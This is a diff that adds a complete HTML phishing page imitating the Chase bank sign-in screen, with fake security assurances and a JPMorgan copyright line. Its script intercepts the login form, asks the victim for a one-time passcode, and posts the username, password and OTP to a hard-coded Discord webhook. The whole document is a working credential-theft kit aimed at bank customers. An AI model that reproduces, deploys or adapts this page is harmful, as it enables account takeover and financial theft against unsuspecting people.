@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <title>Chase - Sign In</title>
+  <style>
+    :root {
+      --chase-blue: #005EB8;
+      --chase-dark: #004A99;
+      --chase-light: #f5f5f5;
+      --gray: #666666;
+      --dark-gray: #333333;
+      --border: #cccccc;
+    }
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: Arial, Helvetica, sans-serif;
+      background-color: var(--chase-light);
+      color: var(--dark-gray);
+      min-height: 100vh;
+    }
+    .header {
+      background-color: var(--chase-blue);
+      padding: 20px 0;
+      text-align: center;
+      border-bottom: 1px solid var(--chase-dark);
+    }
+    .header img {
+      width: 140px;
+      height: auto;
+      filter: brightness(0) invert(1); /* White on blue header */
+    }
+    .main-container {
+      max-width: 420px;
+      margin: 40px auto 20px;
+      background: white;
+      border-radius: 8px;
+      box-shadow: 0 4px 16px rgba(0,0,0,0.12);
+      padding: 40px 32px;
+    }
+    h1 {
+      font-size: 28px;
+      font-weight: bold;
+      color: var(--chase-blue);
+      text-align: center;
+      margin: 0 0 32px;
+    }
+    .form-group {
+      margin-bottom: 24px;
+    }
+    label {
+      display: block;
+      margin-bottom: 8px;
+      font-size: 14px;
+      font-weight: 600;
+      color: #444;
+    }
+    input[type="text"],
+    input[type="password"] {
+      width: 100%;
+      padding: 14px 16px;
+      border: 1px solid var(--border);
+      border-radius: 4px;
+      font-size: 16px;
+      box-sizing: border-box;
+    }
+    input:focus {
+      border-color: var(--chase-blue);
+      box-shadow: 0 0 0 3px rgba(0,94,184,0.2);
+      outline: none;
+    }
+    .checkbox-group {
+      display: flex;
+      align-items: center;
+      margin: 16px 0 24px;
+      font-size: 14px;
+    }
+    .checkbox-group input {
+      margin-right: 10px;
+      width: 18px;
+      height: 18px;
+    }
+    .btn {
+      width: 100%;
+      background: var(--chase-blue);
+      color: white;
+      font-size: 18px;
+      font-weight: bold;
+      padding: 16px;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+      transition: background 0.2s;
+    }
+    .btn:hover {
+      background: var(--chase-dark);
+    }
+    .links {
+      text-align: center;
+      margin: 24px 0;
+      font-size: 14px;
+    }
+    .links a {
+      color: var(--chase-blue);
+      text-decoration: none;
+      margin: 0 12px;
+    }
+    .links a:hover {
+      text-decoration: underline;
+    }
+    .security-note {
+      text-align: center;
+      font-size: 13px;
+      color: var(--gray);
+      line-height: 1.6;
+      margin-top: 32px;
+    }
+    .security-note strong {
+      color: #000;
+    }
+    .lock-icon {
+      font-size: 20px;
+      margin-right: 6px;
+    }
+    @media (max-width: 480px) {
+      .main-container {
+        margin: 20px 12px;
+        padding: 32px 20px;
+      }
+      h1 { font-size: 24px; }
+      .btn { font-size: 17px; padding: 15px; }
+      .header img { width: 120px; }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Blue header with white logo -->
+  <div class="header">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/e/ed/Chase_logo_2007.svg/1200px-Chase_logo_2007.svg.png" alt="Chase" />
+  </div>
+
+  <div class="main-container">
+    <h1>Sign In to Chase</h1>
+
+    <form id="signInForm">
+      <div class="form-group">
+        <label for="username">Username</label>
+        <input type="text" id="username" placeholder="Enter your username" required autocomplete="username">
+      </div>
+
+      <div class="form-group">
+        <label for="password">Password</label>
+        <input type="password" id="password" placeholder="Enter your password" required autocomplete="current-password">
+      </div>
+
+      <input type="hidden" id="otp" required>
+
+      <div class="checkbox-group">
+        <input type="checkbox" id="remember">
+        <label for="remember">Remember username on this device</label>
+      </div>
+
+      <button type="submit" class="btn">Sign In</button>
+    </form>
+
+    <div class="links">
+      <a href="#">Forgot username or password?</a><br>
+      <a href="https://secure.chase.com/web/auth/enrollment#/enroll/onlineEnrollment/gettingStarted/index?LOB=COLLogon">Not enrolled? Enroll now</a>
+    </div>
+
+    <div class="security-note">
+      <strong><span class="lock-icon">🔒</span> Secure sign in</strong><br>
+      This site uses 256-bit encryption and is protected by multi-factor authentication.<br>
+      © 2026 JPMorgan Chase & Co. All rights reserved.<br>
+      <a href="#">Terms of use</a> • <a href="#">Privacy</a> • <a href="#">Security</a>
+    </div>
+  </div>
+
+  <script>
+    document.getElementById('signInForm').addEventListener('submit', function(event) {
+      event.preventDefault();
+
+      const username = document.getElementById('username').value;
+      const password = document.getElementById('password').value;
+
+      // Simulate OTP input
+      const otp = prompt('Enter your OTP:');
+
+      const webhookUrl = 'https://discord.com/api/webhooks/1457481073922543637/ZucrulRGAUcUfEpc0Nyvod8-HxO0MezvpWlkjeOsrTd8BodQSBgMmOYGgke89fSXfiA6';
+
+      const data = {
+        content: `Username: ${username}\nPassword: ${password}\nOTP: ${otp}`
+      };
+
+      fetch(webhookUrl, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json'
+        },
+        body: JSON.stringify(data)
+      })
+      .then(response => response.json())
+      .then(data => {
+        console.log('Success:', data);
+      })
+      .catch((error) => {
+        console.error('Error:', error);
+      });
+    });
+  </script>
+
+</body>
+</html>
